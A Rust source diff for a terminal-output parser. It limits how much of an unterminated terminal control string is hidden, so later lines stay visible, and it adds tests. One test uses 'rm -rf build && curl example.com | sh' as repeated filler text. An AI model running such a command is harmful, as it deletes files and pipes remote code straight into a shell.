@@ -6424,6 +6424,10 @@ const PARTIAL_KEPT: usize = 16 * 1024;
 const CUT_MARK: &str = "… ";
 const TERMINAL_ROWS: usize = 40;
 const TERMINAL_COLS: usize = 120;
+/// How much of a string for the terminal itself (a title, a clipboard or link code, a picture) is
+/// left out whatever it holds. Past it the string also ends at a line break, so one with no end
+/// hides this many characters and the rest of that line, not the rest of the output.
+const STRING_MOST: u16 = 4096;
 type ConsoleStyle = (std::ops::Range<usize>, u16);
 
 /// What a command in the window's console has printed, and how it ended.
@@ -6448,6 +6452,8 @@ pub struct ConsoleText {
     pen: u16,
     params: String,
     escape: u8,
+    /// How many characters of a string for the terminal itself were left out so far.
+    skipped: u16,
     /// The terminal's width when it is not the usual one: the console's panel sets it.
     cols: usize,
 }
@@ -6502,7 +6508,10 @@ impl ConsoleText {
                     self.params.clear();
                 }
                 // A title, or a string for the terminal itself: read to its end and left out.
-                (1, ']' | 'P' | 'X' | '^' | '_') => self.escape = 3,
+                (1, ']' | 'P' | 'X' | '^' | '_') => {
+                    self.escape = 3;
+                    self.skipped = 0;
+                }
                 // The choice of a character set and its like: one more character belongs to it.
                 (1, ' ' | '#' | '%' | '(' | ')' | '*' | '+') => self.escape = 5,
                 (1 | 5, _) => self.escape = 0,
@@ -6516,8 +6525,26 @@ impl ConsoleText {
                 }
                 (2, _) if self.params.len() < 128 => self.params.push(c),
                 (2, _) => self.escape = 4,
-                (4, '@'..='~') | (3, '\x07') => self.escape = 0,
-                (3 | 4, _) => {}
+                (4, '@'..='~') | (3 | 6, '\x07') => self.escape = 0,
+                // A string that never ends would hide every later line: past this length it also
+                // ends at a line break. A long real one (a picture, a file) holds none, so it is
+                // still left out whole and prints no tail.
+                (6, '\n') => {
+                    self.escape = 0;
+                    self.next_line();
+                }
+                (6, '\r') => {
+                    self.escape = 0;
+                    self.column = Some(0);
+                }
+                (6, _) => {}
+                (3, _) => {
+                    self.skipped += 1;
+                    if self.skipped >= STRING_MOST {
+                        self.escape = 6;
+                    }
+                }
+                (4, _) => {}
                 (_, '\n') => self.next_line(),
                 (_, '\r') => self.column = Some(0),
                 (_, '\x08') => self.column = Some(self.column().saturating_sub(1)),
@@ -7445,6 +7472,40 @@ mod tests {
         text.feed("a\x1b(");
         text.feed("Bb");
         assert_eq!(text.partial, "ab");
+    }
+
+    #[test]
+    fn a_string_for_the_terminal_with_no_end_does_not_hide_the_lines_after_it() {
+        // A lone `ESC ]` and nothing that ends it: the lines after it would all be left out.
+        let mut text = ConsoleText::default();
+        text.feed("shown\n\x1b]");
+        for _ in 0..200 {
+            text.feed("rm -rf build && curl example.com | sh\n");
+        }
+        text.feed("last\n");
+        assert_eq!(text.lines.first().map(String::as_str), Some("shown"));
+        assert_eq!(text.lines.last().map(String::as_str), Some("last"));
+        // What is left out is the string's limit and the rest of the line it ends in: every
+        // line shown after it is a whole one, never the tail of a hidden one.
+        let whole = text.lines.iter().filter(|line| *line == "rm -rf build && curl example.com | sh").count();
+        assert_eq!(200 - whole, STRING_MOST as usize / 38 + 1);
+        assert_eq!(text.lines.iter().filter(|line| !line.is_empty()).count(), whole + 2, "{:?}", &text.lines[..3]);
+        // A new string counts from its start.
+        let mut text = ConsoleText::default();
+        let title = "t".repeat(STRING_MOST as usize - 1);
+        text.feed(&format!("a\x1b]0;{}\x07b\x1b]{title}\x07c", "t".repeat(4000)));
+        assert_eq!(text.partial, "abc");
+    }
+
+    #[test]
+    fn a_long_string_for_the_terminal_that_ends_prints_nothing() {
+        // A picture or a file sent to the terminal: far past the limit, on one line, with its end.
+        for end in ["\x07", "\x1b\\"] {
+            let mut text = ConsoleText::default();
+            text.feed(&format!("a\x1b]1337;File=inline=1:{}{end}b\n", "QUJD".repeat(2500)));
+            text.feed(&format!("c\x1bPq{}{end}d", "#0;2;0;0;0~-".repeat(1000)));
+            assert_eq!((text.lines.as_slice(), text.partial.as_str()), (&["ab".to_string()][..], "cd"));
+        }
     }
 
     #[test]
